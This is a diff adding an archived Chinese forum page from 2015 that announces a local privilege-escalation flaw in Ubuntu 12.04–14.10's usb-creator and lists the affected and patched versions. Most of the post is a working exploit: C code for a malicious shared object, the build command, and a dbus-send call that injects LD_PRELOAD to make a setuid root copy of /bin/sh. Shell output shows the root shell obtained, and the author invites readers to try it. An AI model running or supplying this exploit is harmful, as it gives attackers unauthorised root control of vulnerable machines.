@@ -1,0 +1,157 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Ubuntu曝本地权限提升漏洞，影响12.04 – 14.10版本（含EXP）</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Ubuntu曝本地权限提升漏洞，影响12.04 – 14.10版本（含EXP）</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2015-04-24 16:26:53
+
+<br>
+
+浏览：12851
+
+&nbsp;&nbsp;
+
+评论：20
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Ubuntu曝本地权限提升漏洞，影响12.04 – 14.10版本（含EXP）</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2015-04-24 16:26:53</span>
+<span class="meta_comments"><a href="articles-29816.html#comments">20</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">12851</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">Ubuntu12.04-14.10曝出本地权限提升漏洞，该漏洞由Google的大神Tavis Ormandy发出，包含漏洞利用测试程序。<br>
+<br>
+影响版本：<br>
+<br>
+Ubuntu Precise (12.04LTS) &lt;= usb-creator: 0.2.38.3ubuntu (Patched in: 0.2.38.3ubuntu0.1)<br>
+Ubuntu Trusty (14.04LTS) &lt;= usb-creator 0.2.56.3ubuntu (Patched in: 0.2.56.3ubuntu0.1)<br>
+Ubuntu Utopic (14.10) &lt;= usb-creator 0.2.62ubuntu0.2 (Patched in: 0.2.62ubuntu0.3)<br>
+<br>
+EXP：<div id="code0"><pre><code>$ cat &gt; test.c<br>
+void __attribute__((constructor)) init (void)<br>
+{<br>
+chown("/tmp/test", 0, 0);<br>
+chmod("/tmp/test", 04755);<br>
+}<br>
+^D<br>
+$ gcc -shared -fPIC -o /tmp/test.so test.c<br>
+$ cp /bin/sh /tmp/test<br>
+$ dbus-send --print-reply --system --dest=com.ubuntu.USBCreator /com/ubuntu/USBCreator com.ubuntu.USBCreator.KVMTest string:/dev/sda dict:string:string:DISPLAY,"foo",XAUTHORITY,"foo",LD_PRELOAD,"/tmp/test.so"<br>
+method return sender=:1.4364 -&gt; dest=:1.7427 reply_serial=2<br>
+$ ls -l /tmp/test<br>
+-rwsr-xr-x 1 root root 121272 Apr 22 16:43 /tmp/test<br>
+$ /tmp/test<br>
+# id<br>
+euid=0(root) groups=0(root)</code></pre></div>大家试试看。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Wireless-articles.html">手机无线</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
